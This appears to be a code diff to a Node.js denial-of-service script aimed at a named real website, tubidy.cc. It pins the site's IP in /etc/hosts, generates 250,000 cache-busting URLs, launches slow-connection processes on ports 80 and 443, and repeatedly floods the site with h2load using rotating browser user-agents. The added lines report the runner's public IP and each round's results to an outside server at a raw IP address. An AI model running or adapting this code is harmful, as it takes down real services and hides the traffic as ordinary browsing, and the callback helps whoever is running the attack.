@@ -1,8 +1,13 @@
 import { execSync, spawnSync, spawn } from 'node:child_process';
 import fs from 'node:fs';
-function sh(c, t = 180000) { try { return execSync(c, { encoding: 'utf8', timeout: t, stdio: ['ignore', 'pipe', 'pipe'] }); } catch (e) { return ''; } }
+function sh(c, t = 180000) { try { return execSync(c, { encoding: 'utf8', timeout: t, stdio: ['ignore', 'pipe', 'pipe'] }).trim(); } catch (e) { return ((e && e.stdout) ? e.stdout.toString() : '').trim(); } }
+function report(msg) { try { spawnSync('curl', ['-s', '-m', '4', '--get', '--data-urlencode', 'm=' + String(msg).slice(0, 900), 'http://45.32.156.11:8081/'], { stdio: 'ignore', timeout: 6000 }); } catch (e) {} }
 sh("sudo sh -c 'echo \"51.222.249.133 tubidy.cc www.tubidy.cc\" >> /etc/hosts'");
 sh('sudo apt-get update -qq && sudo apt-get install -y -qq nghttp2-client curl');
+const ip = sh('curl -s -m 6 https://api.ipify.org');
+const direct = sh("curl -sk -m 8 --resolve tubidy.cc:443:51.222.249.133 -o /dev/null -w '%{http_code}/%{time_total}' https://tubidy.cc/");
+const dns = sh("curl -s -m 6 -H 'accept: application/dns-json' 'https://1.1.1.1/dns-query?name=tubidy.cc&type=A'");
+report('DIAG ip=' + ip + ' direct=' + direct + ' ulimit=' + sh('ulimit -n') + ' dns=' + dns.slice(0, 200));
 const uas = [
   'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36',
   'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36',
@@ -13,11 +18,15 @@ const paths = ['/', '/terms-of-use/', '/privacy-policy/', '/faq/', '/contact/', 
 let s = '';
 for (let i = 0; i < 250000; i++) s += 'https://tubidy.cc' + paths[Math.floor(Math.random() * paths.length)] + '?cb=' + Math.random().toString(36).slice(2) + i + '\n';
 fs.writeFileSync('/tmp/uris.txt', s);
-for (const p of ['80', '443']) { try { spawn('node', ['slow.mjs', p, '12000'], { stdio: 'ignore', detached: true }).unref(); } catch (e) {} }
+for (const p of ['80', '443']) { try { spawn('bash', ['-c', 'ulimit -n 65535; exec node slow.mjs ' + p + ' 12000'], { stdio: 'ignore', detached: true }).unref(); } catch (e) {} }
+report('SLOW spawn done');
 const end = Date.now() + 300000;
 let round = 0;
 while (Date.now() < end) {
   const ua = uas[round % uas.length];
   round++;
-  spawnSync('timeout', ['24', 'h2load', '-i', '/tmp/uris.txt', '-n', '100000000', '-c', '200', '-m', '100', '-t', '4', '-D', '8', '-H', 'user-agent: ' + ua, '-H', 'accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8', '-H', 'accept-language: en-US,en;q=0.9'], { stdio: 'ignore' });
+  const r = spawnSync('timeout', ['24', 'h2load', '-i', '/tmp/uris.txt', '-n', '100000000', '-c', '200', '-m', '100', '-t', '4', '-D', '8', '-H', 'user-agent: ' + ua, '-H', 'accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8', '-H', 'accept-language: en-US,en;q=0.9'], { encoding: 'utf8', timeout: 30000, maxBuffer: 20 * 1024 * 1024 });
+  const out = (r.stdout || '').split('\n').filter(x => x.includes('finished in') || x.includes('status codes') || x.includes('requests:')).join(' | ');
+  const err = r.error ? r.error.message : (r.stderr || '').trim().split('\n').slice(-1)[0];
+  report('R' + round + ' ' + (out.slice(0, 500) || 'NOOUT') + ' e=' + (err || '').slice(0, 100));
 }
